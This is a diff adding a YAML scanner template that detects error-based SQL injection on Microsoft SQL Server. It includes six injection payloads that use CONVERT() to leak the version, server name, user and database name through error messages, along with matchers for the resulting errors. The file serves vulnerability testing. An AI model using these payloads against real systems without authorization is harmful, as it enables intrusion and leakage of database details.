@@ -1,0 +1,35 @@
+id: sqli-mssql-convert-error
+
+info:
+  name: 'MSSQL Error-Based Injection — CONVERT() Data Extraction'
+  severity: 'critical'
+  description: |
+    MSSQL CONVERT() 함수로 타입 변환 에러를 유발해 DB 정보를
+    에러 메시지에 노출시키는 기법 탐지.
+    "Conversion failed when converting the ... value '...' " 메시지 확인.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "1 AND 1=CONVERT(int,@@version)--"
+  - "1 AND 1=CONVERT(int,@@servername)--"
+  - "1 AND 1=CONVERT(int,user_name())--"
+  - "1 AND 1=CONVERT(int,db_name())--"
+  - "' AND 1=CONVERT(int,@@version)--"
+  - "' AND 1=CONVERT(int,user_name())--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'conversion failed when converting'
+      - 'microsoft sql server'
+      - 'microsoft ole db'
+
+  - type: regex
+    regex:
+      - 'Conversion failed when converting the .*value .Microsoft SQL'
+      - 'Conversion failed when converting the .*value .\d{4}'
